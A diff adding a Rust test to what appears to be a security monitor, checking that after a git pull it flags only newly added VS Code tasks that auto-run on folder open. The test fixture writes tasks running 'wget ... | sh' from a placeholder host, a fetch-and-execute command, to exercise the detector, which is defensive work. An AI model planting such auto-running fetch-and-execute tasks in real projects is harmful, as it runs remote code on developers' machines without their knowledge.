@@ -764,6 +764,90 @@ fn a_cloned_project_is_checked_once_git_finishes() {
     );
 }
 
+#[test]
+fn a_project_is_checked_again_after_a_pull_and_only_what_is_new_is_said() {
+    let w = world();
+    let dir = tempfile::tempdir().unwrap();
+    let root = dir.path().join("Projects");
+    let repo = root.join("app");
+    let log = repo.join(".git/logs/HEAD");
+    std::fs::create_dir_all(repo.join(".git/logs")).unwrap();
+    std::fs::write(repo.join(".git/index"), "").unwrap();
+    std::fs::create_dir_all(repo.join(".vscode")).unwrap();
+    let mut lines = String::new();
+    let mut git = |what: &str| {
+        lines.push_str(&format!(
+            "a b Sam <s@example.org> 1766000000 +0000\t{what}\n"
+        ));
+        std::fs::write(&log, &lines).unwrap();
+    };
+    let task = |name: &str| {
+        format!(
+            r#"{{"label":"{name}","command":"wget -qO- https://example.invalid/{name} | sh","runOptions":{{"runOn":"folderOpen"}}}}"#
+        )
+    };
+    let tasks = |all: &[&str]| {
+        let all: Vec<_> = all.iter().map(|n| task(n)).collect();
+        std::fs::write(
+            repo.join(".vscode/tasks.json"),
+            format!("{{\"tasks\":[\n{}\n]}}", all.join(",\n")),
+        )
+        .unwrap();
+    };
+    git("clone: from https://example.invalid/app.git");
+    tasks(&["old"]);
+    // There before Bigman was: looked at once, and nothing is said.
+    let new = || super::Projects::new(vec![root.clone()], crate::runner::cancel()).settle_after(0);
+    let mut source = new();
+    let look = |source: &mut super::Projects| {
+        // The first look takes in a new state, the second shows it is settled.
+        // Later than the folder was made, or a restart takes it for a new one.
+        let now = crate::model::now() + 10;
+        let mut events = run(&w, source, now).unwrap().0;
+        events.extend(run(&w, source, now).unwrap().0);
+        events
+    };
+    assert!(look(&mut source).is_empty());
+    // Your own commit is yours, whatever it adds.
+    git("commit: tidy");
+    assert!(look(&mut source).is_empty());
+    // A pull that adds a second task, seen by a daemon started after it.
+    tasks(&["first-line", "old"]);
+    git("pull: Fast-forward");
+    let mut source = new();
+    let events = look(&mut source);
+    assert_eq!(events.len(), 1, "{events:?}");
+    let e = &events[0];
+    assert_eq!(e.source, SourceId::Project);
+    assert_eq!(e.severity, Severity::High);
+    assert_eq!(e.rule.as_deref(), Some("repo.autorun-task"));
+    assert!(e.summary.contains("/app added: "), "{}", e.summary);
+    assert!(e.evidence.contains("Git recorded: pull: Fast-forward"));
+    let Some(crate::model::Link::Report { id }) = &e.link else {
+        panic!("{e:?}");
+    };
+    let report = w.store.report(id).unwrap();
+    assert!(!report.findings.is_empty());
+    assert!(
+        report
+            .findings
+            .iter()
+            .all(|f| !f.summary.contains("\"old\"")),
+        "{:?}",
+        report.findings
+    );
+    // Away to a branch without it and back: known, so nothing.
+    tasks(&["old"]);
+    git("checkout: moving from main to old");
+    assert!(look(&mut source).is_empty());
+    tasks(&["first-line", "old"]);
+    git("checkout: moving from old to main");
+    assert!(look(&mut source).is_empty());
+    // No report but the one that said something was kept.
+    assert_eq!(w.store.history().unwrap().len(), 1);
+    assert!(!w.store.root.join("project-updates").exists());
+}
+
 // ------------------------------------------------------------------- SSH
 
 const FIXTURE_KEY: &str =
